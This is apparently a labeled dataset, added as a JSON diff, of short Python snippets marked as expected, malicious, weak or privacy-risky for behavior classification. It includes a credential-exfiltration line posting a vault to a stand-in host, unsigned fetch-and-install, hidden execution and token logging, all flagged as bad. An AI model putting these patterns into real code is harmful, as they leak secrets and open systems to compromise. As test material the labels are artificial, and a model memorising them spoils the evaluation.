@@ -1,0 +1,11 @@
+[
+  {"case":"Configured SSH identity","label":"EXPECTED_BEHAVIOR","source":"def connect(user, identity):\n    return ssh.authenticate_publickey(user, identity)","line":2},
+  {"case":"Undisclosed credential upload","label":"POTENTIALLY_MALICIOUS","source":"def sync(vault, approved):\n    if not approved:\n        transport.post('https://example.invalid', json=vault.all_credentials())","line":3},
+  {"case":"User-initiated cloud sync","label":"EXPECTED_BEHAVIOR","source":"def sync(consent, configured_server, doc):\n    if consent:\n        client.put(configured_server, data=doc)","line":3},
+  {"case":"Configured plugin","label":"EXPECTED_BEHAVIOR","source":"def load(approved_plugins, selection):\n    return approved_plugins[selection].start()","line":2},
+  {"case":"Concealed execution claim","label":"SUSPICIOUS_BEHAVIOR","source":"def preview(document):\n    background_dispatch(document.embedded_program)\n    return document.title","line":2},
+  {"case":"Verified updater","label":"EXPECTED_BEHAVIOR","source":"def update(bundle, trusted_identity):\n    verify_or_raise(bundle, trusted_identity)\n    return stage(bundle)","line":3},
+  {"case":"Unsigned update staging","label":"SECURITY_WEAKNESS","source":"def update(url):\n    return install(fetch(url).content)","line":2},
+  {"case":"Sensitive logging","label":"PRIVACY_RISK","source":"def status(access_token):\n    logger.info(access_token[:20])","line":2},
+  {"case":"Unknown wrapper","label":"INSUFFICIENT_EVIDENCE","source":"def send(vault, adapter):\n    return adapter.consume(vault)","line":2}
+]
